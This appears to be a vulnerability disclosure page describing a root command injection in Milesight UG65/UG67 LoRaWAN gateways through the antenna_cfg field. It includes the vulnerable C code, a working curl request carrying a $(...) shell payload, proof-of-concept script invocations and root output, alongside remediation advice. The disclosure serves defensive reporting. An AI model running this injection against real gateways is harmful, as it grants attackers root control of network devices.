@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="author" content="Sarthak Misraa">
+<title>Authenticated Command Injection in Radio Antenna Configuration | Duckie</title>
+<link rel="stylesheet" href="../../../style.css">
+<link rel="stylesheet" href="../../vulns.css">
+<link rel="stylesheet" href="../../../styles/dracula.css">
+<script defer src="../../../js/highlight.pack.js"></script>
+</head>
+<body>
+<nav aria-label="Breadcrumb"><a href="../../../index.html">Home</a> | <a href="../../index.html">Vulnerabilities</a> | <a href="../index.html">Milesight</a></nav>
+<main><h1 id="authenticated-command-injection-in-radio-antenna-configuration">Authenticated Command Injection in Radio Antenna Configuration</h1>
+<h2 id="tags">Tags</h2>
+<p><code>authenticated</code>, <code>low_privilege</code>, <code>command_injection</code>, <code>rce</code>, <code>root_rce</code>, <code>tested</code></p>
+<h2 id="disclosure-information">Disclosure information</h2>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Vendor</td>
+<td>Milesight</td>
+</tr>
+<tr>
+<td>Product</td>
+<td>UG65 and UG67 LoRaWAN gateways</td>
+</tr>
+<tr>
+<td>Tested firmware</td>
+<td><code>60.0.0.50</code></td>
+</tr>
+<tr>
+<td>Component</td>
+<td><code>lora_gateway_ubus</code> (<code>yruo_loragw</code> ubus object), reached through <code>/cgi</code></td>
+</tr>
+<tr>
+<td>Vulnerability class</td>
+<td>CWE-78, OS command injection</td>
+</tr>
+<tr>
+<td>Authentication</td>
+<td>Authenticated low-privilege Read-Write user (<code>ysrole: 1</code>); administrator credentials not required</td>
+</tr>
+<tr>
+<td>Validation status</td>
+<td>Dynamically tested; root shell from Read-Write (<code>ysrole: 1</code>), confirmed by the researcher</td>
+</tr>
+<tr>
+<td>Suggested severity</td>
+<td>High; authenticated low-privilege root RCE</td>
+</tr>
+<tr>
+<td>Discovery date</td>
+<td>2026-10-23</td>
+</tr>
+</tbody>
+</table></div>
+<h2 id="summary">Summary</h2>
+<p>The <code>yruo_loragw</code> ubus object is served by <code>lora_gateway_ubus</code>. Its <code>set</code> method handles the <code>radios</code> base, used by the <em>Packet Forwarder -&gt; Radio Settings</em> page (<code>www/view/packetforward/radios.js</code>). For each concentrator module, the page configures the antenna combination (<code>antenna_cfg</code>), radio frequencies, and FSK settings. <code>_set_radios_settings</code> (<code>lora_gateway_ubus.c</code>) stores the user-supplied <code>antenna_cfg</code> string into the per-radio configuration and persists it to <code>/etc/quagga/lora/local_conf.json</code>.</p>
+<p>When the gateway configuration is read back during the parse/apply path of the same <code>set</code> request, the per-radio <code>antenna_cfg</code> value is written to <code>/tmp/antenna_cfg</code> by inserting it, without escaping, inside the <strong>double quotes</strong> of a shell command passed to <code>system()</code>:</p>
+<pre><code class="language-c">antenna_cfg = json_object_get_string(sx130x_conf, "antenna_cfg");
+snprintf(radio-&gt;antenna_cfg, 0x40, "%s", antenna_cfg);
+...
+memset(cmd, 0, 0x200);
+snprintf(cmd, 0x200, "echo \"%s\" &gt; /tmp/antenna_cfg", radio-&gt;antenna_cfg);
+system(cmd);                    /* lora_gateway_ubus runs as root */
+</code></pre>
+<p>Shell expansion executes the supplied command as root during the same <code>set</code> request; no separate apply is needed. The <a href="security-disclosure-antenna-cfg-command-injection.html#sink-unescaped-interpolation-into-a-shell">sink analysis</a> explains the supported substitution and quote-breakout forms.</p>
+<p>The web UI renders <code>antenna_cfg</code> as radio buttons (<code>ITXIRX</code>, <code>OTXRX</code>, ...); the backend applies no validation before the shell, so the restriction is client-side only.</p>
+<p>The researcher confirmed root command execution through <code>antenna_cfg</code> using a lower-privilege Read-Write account (<code>ysrole: 1</code>): the request returned <code>status:0</code> and the command output was <code>uid=0(root)</code>. Administrator credentials are not required for this confirmed path. The <a href="security-disclosure-antenna-cfg-command-injection.html#authentication-and-validation">validation record</a> also retains the earlier administrator test.</p>
+<p>This is the <code>radios</code> / <code>antenna_cfg</code> sink: the gateway configuration parser reads <code>local_conf.json</code> and writes <code>/tmp/antenna_cfg</code>. It is distinct from the other handlers in the same service.</p>
+<h2 id="authentication-and-validation">Authentication and validation</h2>
+<div aria-label="Scrollable table" class="table-scroll" role="region" tabindex="0"><table>
+<thead>
+<tr>
+<th>Item</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Entry point</td>
+<td><code>POST /cgi</code>, <code>yruo_loragw.set</code>, <code>base=radios</code></td>
+</tr>
+<tr>
+<td>Tested accounts</td>
+<td>Read-Write (<code>ysrole: 1</code>), confirmed by the researcher; web administrator <code>admin</code> in the earlier proof</td>
+</tr>
+<tr>
+<td>Tested input</td>
+<td><code>antenna_cfg</code></td>
+</tr>
+<tr>
+<td>Read-Write result</td>
+<td><code>antenna_cfg</code>: <code>status:0</code>; <code>uid=0(root)</code></td>
+</tr>
+<tr>
+<td>Dynamic validation</td>
+<td>Researcher-confirmed dynamic testing produced a root shell from the Read-Write role; the supplied result matrix records <code>status:0</code> and <code>uid=0(root)</code></td>
+</tr>
+<tr>
+<td>Confirmed exploitation role</td>
+<td>Low-privilege Read-Write (<code>ysrole: 1</code>)</td>
+</tr>
+</tbody>
+</table></div>
+<p>See the shared web session procedure and authorization evidence.</p>
+<p>The recorded request stored <code>antenna_cfg</code> in <code>local_conf.json</code> and executed the shell substitution while parsing the configuration in the same request. No separate apply was needed in the test environment.</p>
+<h2 id="threat-model-assessment">Threat-model assessment</h2>
+<p>The administrator used in the earlier proof can also use the documented <code>admin</code> SSH login when SSH is enabled and reachable. Milesight distinguishes its administrator configuration CLI from the root Linux shell; SSH access alone does not establish unrestricted root access. <a href="https://support.milesight-iot.com/support/solutions/articles/73000607107-how-to-access-the-command-line-interface-cli-">Milesight CLI documentation</a>.</p>
+<p>Milesight also documents enabling Node-RED, signing in with the gateway credentials, and executing a script with <code>su - root -c</code>. This provides a supported administrator route to root command execution. <a href="https://support.milesight-iot.com/support/solutions/articles/73000664022-node-red-example-set-up-iptables-rules-for-restricting-access-from-specific-ips">Milesight Node-RED example</a>.</p>
+<p>The researcher confirms that this finding was dynamically tested and yields a root shell from the low-privilege Read-Write role (<code>ysrole: 1</code>). This supersedes the earlier administrator-only assessment. The administrator's documented SSH and Node-RED access is background context; the demonstrated attack starts with Read-Write credentials and obtains root execution through command injection.</p>
+<h2 id="proof-of-concept">Proof of concept</h2>
+<p>The researcher confirms dynamic root-shell exploitation from Read-Write (<code>ysrole: 1</code>). The examples and full transcripts below retain the original reproduction artifacts; the validation record above includes the confirmed low-privilege result.</p>
+<p>The following was executed against firmware <code>60.0.0.50</code> in the isolated test environment. <code>&lt;gateway&gt;</code> is the management interface (HTTPS by default).</p>
+<p>poc_antenna_cfg_rce.py:</p>
+<pre><code class="language-sh">.venv/bin/python poc_antenna_cfg_rce.py --host 127.0.0.1 --port 18443 --command 'id &gt; /tmp/duckie; echo duckie &gt;&gt; /tmp/duckie'
+</code></pre>
+<pre><code class="language-sh">.venv/bin/python provision_rw_user.py --host 127.0.0.1 --port 18443
+</code></pre>
+<h3 id="step-1-obtain-a-session">Step 1 - Obtain a session</h3>
+<p>Follow the shared web login procedure using the assigned Read-Write account credentials, verify that the login result identifies <code>ysrole: 1</code>, and save that session as <code>cookies.txt</code> when reproducing the confirmed <code>antenna_cfg</code> path. The shared <code>admin</code> example and the full transcripts below describe the earlier administrator reproduction.</p>
+<h3 id="step-2-inject-through-the-radio-settings-handler">Step 2 - Inject through the radio settings handler</h3>
+<p>First fetch the current values to preserve the remaining radio configuration. Then submit those values in a <code>set</code> request with a crafted <code>antenna_cfg</code>:</p>
+<pre><code class="language-bash">curl -sk -b cookies.txt -X POST https://&lt;gateway&gt;/cgi \
+  -H 'Content-Type: application/json' \
+  -d '{"id":2,"execute":1,"core":"yruo_loragw","function":"set","values":[{"base":"radios","index":0,"value":{"antenna_cfg":"$(id&gt;/tmp/duckie;echo duckie&gt;&gt;/tmp/duckie)","diplexer":false,"region_freq":0,"radio_0_freq":"867.5","radio_1_freq":"868.5","multi_enable_0":true,"multi_radio_0":1,"multi_freq_0":"868.1","multi_enable_1":true,"multi_radio_1":1,"multi_freq_1":"868.3","multi_enable_2":true,"multi_radio_2":1,"multi_freq_2":"868.5","multi_enable_3":true,"multi_radio_3":0,"multi_freq_3":"867.1","multi_enable_4":true,"multi_radio_4":0,"multi_freq_4":"867.3","multi_enable_5":true,"multi_radio_5":0,"multi_freq_5":"867.5","multi_enable_6":true,"multi_radio_6":0,"multi_freq_6":"867.7","multi_enable_7":true,"multi_radio_7":0,"multi_freq_7":"867.9","lora_enable":true,"lora_radio":1,"lora_freq":"868.3","lora_bandwidth":5,"spread_factor":0,"fsk_enable":true,"fsk_radio":1,"fsk_freq":"868.8","fsk_bandwidth":4,"datarate":50000}}]}'
+</code></pre>
+<pre><code class="language-json">{"id":2,"model":"...","rtver":"60.0.0.50","status":0,"result":[{}]}
+</code></pre>
+<h3 id="step-3-verify-command-execution-as-root">Step 3 - Verify command execution as <code>root</code></h3>
+<pre><code class="language-text"># cat /tmp/duckie
+uid=0(root) gid=0(root)
+duckie
+
+# grep -o '"antenna_cfg"[^,]*' /etc/quagga/lora/local_conf.json
+"antenna_cfg": "$(id&gt;\/tmp\/duckie;echo duckie&gt;&gt;\/tmp\/duckie)"
+
+# cat /tmp/antenna_cfg          # empty: substitution output went to the proof file
+</code></pre>
+<p>Reproduced end to end in the test environment on 2026-10-23: the crafted <code>yruo_loragw.set</code> stored the payload into <code>local_conf.json</code> and the parser executed the substitution as <code>uid=0(root)</code> during the same request. The written <code>/tmp/antenna_cfg</code> contains the empty substitution result, confirming the command executed during the <code>echo</code>, not merely that a malformed file was written.</p>
+<h2 id="affected-assets">Affected assets</h2>
+<ul>
+<li>Vulnerable component:</li>
+</ul>
+<pre><code class="language-text">/usr/sbin/lora_gateway_ubus
+</code></pre>
+<ul>
+<li>Files written by the vulnerable command and its input:</li>
+</ul>
+<pre><code class="language-text">/tmp/antenna_cfg                              (sink output)
+/etc/quagga/lora/local_conf.json              (persists the injected field)
+</code></pre>
+<ul>
+<li>Service path used in the local test:</li>
+</ul>
+<pre><code class="language-text">TCP 443/80 -&gt; nginx
+           -&gt; uhttpd (ubus plugin: -u /cgi)
+           -&gt; POST /cgi
+           -&gt; uhttpd_ubus.so dispatcher (session check)
+           -&gt; ubus: yruo_loragw.set base=radios    (served by lora_gateway_ubus, root)
+           -&gt; _set_radios_settings stores antenna_cfg -&gt; local_conf.json
+           -&gt; gateway-conf parse (same request)
+           -&gt; snprintf("echo \"%s\" &gt; /tmp/antenna_cfg", antenna_cfg)
+           -&gt; system(...)
+</code></pre>
+<h2 id="technical-details">Technical details</h2>
+<h3 id="request-routing">Request routing</h3>
+<p><code>radios</code> contains the packet-forwarder radio settings. The request schema below matches the shipped web client, <code>www/view/packetforward/radios.js</code>, which saves the values through the generic form helper <code>addsave('yruo_loragw', 'set', ...)</code>:</p>
+<pre><code class="language-json">{
+  "id": 2,
+  "execute": 1,
+  "core": "yruo_loragw",
+  "function": "set",
+  "values": [
+    {
+      "base": "radios",
+      "index": 0,
+      "value": {
+        "antenna_cfg": "&lt;attacker-controlled&gt;",
+        "region_freq": 0,
+        "radio_0_freq": "867.5",
+        "radio_1_freq": "868.5",
+        "...": "remaining per-radio fields"
+      }
+    }
+  ]
+}
+</code></pre>
+<p><code>_set_radios_settings</code> (debug string <code>_set_radios_settings</code> @0x2ef90, function at file offset <code>0x12cb0</code>) iterates through the <code>value</code> attributes, matching the field names <code>region_freq</code> and <code>antenna_cfg</code>, and stores the antenna string into the per-radio structure (stride <code>0x248</code>, field offset <code>+0x41</code>). The configuration is serialized to <code>/etc/quagga/lora/local_conf.json</code> (<code>SX130x_conf</code> radio sections) and the subsequent parse/apply path writes <code>/tmp/antenna_cfg</code> during the same request.</p>
+<h3 id="sink-unescaped-interpolation-into-a-shell">Sink (unescaped interpolation into a shell)</h3>
+<p>Two call sites in the gateway-conf parse paths build the same command:</p>
+<pre><code class="language-c">/* site 1: gateway-conf parse used by the radios/general path */
+snprintf(cmd, 0x200, "echo \"%s\" &gt; /tmp/antenna_cfg", radio-&gt;antenna_cfg);
+system(cmd);        /* format string @0x2c090,
+                       snprintf @0x20304 (call via GOT @0x4fce8),
+                       system   @0x20314 (call via GOT @0x4fdb0) */
+
+/* site 2: region-conf parse (FUN_00218a0), also called from
+   _set_ns_gen_settings after network-server settings change */
+snprintf(cmd, 0x200, "echo \"%s\" &gt; /tmp/antenna_cfg", radio-&gt;antenna_cfg);
+system(cmd);        /* snprintf @0x21c50, system @0x21c60 */
+</code></pre>
+<p>The <code>%s</code> value is placed inside a double-quoted shell string. Double quotes allow shell expansion of <code>$</code>, <code>$( )</code>, and <code>`</code>, so an <code>antenna_cfg</code> such as <code>$(cmd)</code> or <code>`cmd`</code> executes <code>cmd</code> with the privileges of <code>lora_gateway_ubus</code> (<code>root</code>). A <code>"</code> in the value additionally breaks out of the quoting context entirely. No character filtering, escaping, or structured write (<code>fopen</code>/<code>fprintf</code>) is used on this path.</p>
+<h3 id="client-side-validation-only">Client-side validation only</h3>
+<p><code>www/view/packetforward/radios.js</code> collects <code>antenna_cfg</code> from <code>input[name="antenna"]</code> radio buttons (values such as <code>ITXIRX</code>, <code>OTXRX</code>). There is no backend validation of the value before it is interpolated into the shell command; the request can be issued directly to <code>/cgi</code>, bypassing the UI entirely.</p>
+<h3 id="related-observation">Related observation</h3>
+<p>The same parse loop renders the packet-forwarder type file with six interpolated values:</p>
+<pre><code class="language-c">snprintf(cmd, 0x200, "echo \"%s %d %s %s %s %s\" &gt; /tmp/pkt_fwd_type",
+         serv_type, serv_enabled, serv_addr, ...);
+system(cmd);        /* format @0x2caa8, snprintf @0x1d4d8 (fcn.0001ba64) and
+                       @0x1fcec; at least serv_type/serv_addr originate from
+                       the packet-forwarder server list */
+</code></pre>
+<p><code>serv_addr</code> is a user-supplied field of the <code>general_conf</code> server list (<a href="security-disclosure-basicstation-uri-command-injection.html#request-routing">MS-05 request schema</a>). It feeds another command-injection sink. It was not separately exercised; it shares the remediation below.</p>
+<h2 id="security-impact">Security impact</h2>
+<p>The researcher-confirmed request using Read-Write (<code>ysrole: 1</code>) converted lower-privilege web configuration access into command execution as root through <code>antenna_cfg</code>, with <code>status:0</code> and <code>uid=0(root)</code>. See the shared impact and limits.</p>
+<h2 id="attack-prerequisites">Attack prerequisites</h2>
+<ol>
+<li>Reach the gateway's HTTP or HTTPS management interface.</li>
+<li>Obtain a valid Read-Write web session (<code>ysrole: 1</code>), confirmed sufficient for <code>antenna_cfg</code>. Administrator access is not required.</li>
+<li>Submit a radio configuration accepted by the handler, preserving the other fields needed for that device's radio setup.</li>
+</ol>
+<p>The sink ran during the <code>set</code> request in the test environment. It did not require a separate apply or restart.</p>
+<h2 id="recommended-remediation">Recommended remediation</h2>
+<ol>
+<li>Write <code>/tmp/antenna_cfg</code> and <code>/tmp/pkt_fwd_type</code> directly with file APIs.</li>
+<li>Validate <code>antenna_cfg</code> against supported codes (<code>ITXIRX</code>, <code>OTXRX</code>, ...), and validate every field written to <code>/tmp/pkt_fwd_type</code>.</li>
+<li>Apply the shared shell-removal, authorization, and audit controls.</li>
+</ol>
+<h2 id="notes-on-scope">Notes on scope</h2>
+<p>See the shared testing scope.</p>
+<ul>
+<li>The radio configuration was restored (<code>antenna_cfg</code> back to <code>OTXRX</code>, <code>local_conf.json</code> rewritten) and the proof files removed after verification.</li>
+<li>The injected command used for verification only wrote a marker file (<code>/tmp/duckie</code>); no destructive or persistent actions were performed.</li>
+</ul></main>
+<footer><a href="../../../index.html">Home</a> | <a href="../../index.html">Vulnerabilities</a> | <a href="../index.html">Milesight</a></footer>
+<script>window.addEventListener('DOMContentLoaded', function () { if (window.hljs) hljs.highlightAll(); });</script>
+</body>
+</html>
